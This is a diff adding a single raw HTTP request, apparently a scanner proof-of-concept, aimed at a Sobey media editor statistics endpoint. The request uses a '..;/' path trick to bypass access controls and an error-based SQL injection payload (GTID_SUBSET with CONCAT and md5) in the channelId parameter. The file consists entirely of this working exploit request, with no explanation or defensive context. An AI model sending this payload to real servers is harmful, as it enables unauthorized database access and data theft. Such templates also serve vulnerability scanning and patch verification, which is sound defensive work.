@@ -1,0 +1,5 @@
+GET /sobey-mchEditor/js/..;/mch/Jzt/statistics/countJztArticleGroupByChannel2?siteCode=&token=&userCode=admin&channelId=1&catalogid=1&channelId=1+AND+GTID_SUBSET%28CONCAT%280x7e%2C%28SELECT+%28ELT%281709%3D1709%2C1%29%29%29%2Cmd5%281%29%29%2C1709%29 HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/[REDACTED] Safari/537.36
